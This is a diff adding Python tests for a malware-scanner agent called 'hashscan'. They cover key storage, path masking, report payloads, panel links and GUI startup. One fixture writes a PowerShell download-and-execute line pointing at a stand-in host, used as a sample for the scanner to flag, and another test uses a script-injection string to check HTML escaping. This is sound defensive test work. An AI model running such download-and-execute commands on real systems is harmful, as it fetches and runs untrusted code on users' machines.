@@ -1,0 +1,128 @@
+import json
+import sys
+from pathlib import Path
+
+import pytest
+
+from hashscan import credentials
+from hashscan.agent import core
+from hashscan.feeds import get_auth_key
+from hashscan.scanner import FileResult, ScanReport
+
+
+def fake_report(n_flagged=2, home="/home/arthur"):
+    r = ScanReport(root=f"{home}/Downloads")
+    for i in range(n_flagged):
+        r.files.append(FileResult(path=f"{home}/Downloads/s{i}.ps1", size=10, sha256="a" * 64,
+                                  findings=[{"type": "yara", "rule": "x.Y", "severity": "high",
+                                             "detail": "teste"}]))
+    r.files.append(FileResult(path=f"{home}/Downloads/ok.txt", size=1, sha256="b" * 64))
+    return r
+
+
+# --- chave -------------------------------------------------------------------
+def test_chave_salva_e_le():
+    assert credentials.load_key() is None
+    path = credentials.save_key("  minha-chave-123  ")
+    assert credentials.load_key() == "minha-chave-123"
+    if sys.platform == "win32":
+        assert b"minha-chave-123" not in path.read_bytes()  # criptografada pela DPAPI
+    else:
+        assert oct(path.stat().st_mode)[-3:] == "600"
+    credentials.delete_key()
+    assert credentials.load_key() is None
+
+
+def test_chave_vazia_recusada():
+    with pytest.raises(ValueError):
+        credentials.save_key("   ")
+
+
+def test_ordem_da_chave(monkeypatch):
+    credentials.save_key("salva")
+    assert get_auth_key(None) == "salva"
+    monkeypatch.setenv("ABUSECH_AUTH_KEY", "ambiente")
+    assert get_auth_key(None) == "ambiente"
+    assert get_auth_key("linha-de-comando") == "linha-de-comando"
+
+
+# --- payload do painel -------------------------------------------------------
+def test_mascara_pasta_do_usuario():
+    assert core.mask_path("/home/arthur/Downloads/a.exe", Path("/home/arthur")) == "~/Downloads/a.exe"
+    assert core.mask_path(r"C:\Users\Arthur\x.ps1", Path(r"c:\users\arthur")) == r"~\x.ps1"
+    assert core.mask_path("/tmp/a", Path("/home/arthur")) == "/tmp/a"
+
+
+def test_payload_so_leva_suspeitos_e_mascara(monkeypatch):
+    monkeypatch.setattr(core.Path, "home", staticmethod(lambda: Path("/home/arthur")))
+    p = core.build_payload(fake_report(), 1.234, host="PC")
+    assert p["root"] == "~/Downloads"
+    assert [f["path"] for f in p["flagged"]] == ["~/Downloads/s0.ps1", "~/Downloads/s1.ps1"]
+    assert p["summary"]["scanned"] == 3 and p["truncated"] == 0
+    assert "ok.txt" not in json.dumps(p)
+
+
+def test_payload_limita_quantidade():
+    p = core.build_payload(fake_report(5), 1, host="PC", limit=3)
+    assert len(p["flagged"]) == 3 and p["truncated"] == 2
+
+
+def test_codifica_e_decodifica():
+    p = core.build_payload(fake_report(), 1, host="PC-ção")
+    enc = core.encode_payload(p)
+    assert set(enc) <= set("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789-_")
+    assert core.decode_payload(enc) == p
+
+
+def test_link_do_painel_e_limite(monkeypatch):
+    cfg = {"panel_url": "https://painel.exemplo/#velho", "mask_paths": True}
+    link = core.panel_link(fake_report(), 1, cfg)
+    assert link.startswith("https://painel.exemplo/#r=")
+    monkeypatch.setattr(core, "MAX_FRAGMENT", 10)
+    assert core.panel_link(fake_report(), 1, cfg) is None
+
+
+def test_launcher_escapa_html(tmp_path):
+    url = "https://p.exemplo/#r=abc</script><script>alert(1)"
+    html = core.write_launcher(url, tmp_path / "l.html").read_text(encoding="utf-8")
+    assert "</script><script>alert" not in html
+    assert "location.replace(" in html
+
+
+def test_config_padrao_e_salva():
+    cfg = core.load_config()
+    assert cfg["panel_url"] == core.PANEL_URL and cfg["mask_paths"] is True
+    cfg["last_folder"] = "/x"
+    core.save_config(cfg)
+    assert core.load_config()["last_folder"] == "/x"
+
+
+def test_scan_do_agente_salva_relatorio(tmp_path):
+    pasta = tmp_path / "p"
+    pasta.mkdir()
+    (pasta / "x.ps1").write_text("Invoke-WebRequest https://e.invalid/a -OutFile a.exe\nStart-Process a.exe")
+    report, elapsed = core.run_scan(pasta)
+    assert len(report.flagged) == 1
+    path = core.save_report(report, elapsed)
+    data = json.loads(path.read_text(encoding="utf-8"))
+    assert data["summary"]["flagged"] == 1 and "generated_at" in data
+
+
+def test_selftest_do_exe():
+    pytest.importorskip("tkinter")
+    from hashscan.agent.gui import selftest
+    assert selftest() == 0
+
+
+def test_janela_abre_e_fecha():
+    tk = pytest.importorskip("tkinter")
+    from hashscan.agent.gui import AgentApp
+    credentials.save_key("x")  # não abre o diálogo da chave
+    try:
+        root = tk.Tk()
+    except tk.TclError:
+        pytest.skip("sem tela disponível")
+    root.withdraw()
+    app = AgentApp(root)
+    assert "chave salva" in app.status.get()
+    root.destroy()
